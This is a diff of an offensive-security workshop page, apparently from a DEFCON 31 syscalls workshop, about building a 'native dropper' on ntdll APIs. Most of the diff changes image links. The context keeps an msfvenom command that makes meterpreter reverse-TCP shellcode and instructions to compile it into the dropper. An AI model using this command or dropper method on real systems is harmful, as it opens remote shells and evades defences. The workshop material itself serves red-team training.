@@ -1,9 +1,9 @@
 ## Exercise: Native Dropper
 In this exercise we will make the first modification to the Win32 dropper, replacing the Windows APIs (kernel32.dll) with **native APIs** also called **native functions** (ntdll.dll). We will create a dropper based on native APIs and call it **native dropper**.
 <details>
-     <p align="center">
-<img width="900" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/63b5a89f-f674-47b3-83c6-30f29f45b9cb.png">
-</p>
+     
+![01](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/662ae858-97bc-40f5-8cb8-8f8f2077b554)
+
 </details>
 
 ## Exercice tasks:
@@ -153,9 +153,7 @@ Again, we will create our meterpreter shellcode with msfvenom in Kali Linux. To 
 ```
 msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=IPv4_Redirector_or_IPv4_Kali LPORT=80 -f c > /tmp/shellcode.txt
 ```
-<p align="center">
-<img width="696" alt="image" src="https://user-images.githubusercontent.com/50073731/235358025-7267f8c6-918e-44e9-b767-90dbd9afd8da.png">
-</p>
+<img width="696" alt="02" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/f61ce8c6-06f2-4b02-bcc5-d401d6f157f4">
 
 The shellcode can then be copied into the native dropper poc by replacing the placeholder at the unsigned char, and the poc can be compiled as an x64 release.<p align="center">
 <img width="479" alt="image" src="https://user-images.githubusercontent.com/50073731/235414557-d236582b-5bab-4754-bd12-5f7817660c3a.png">
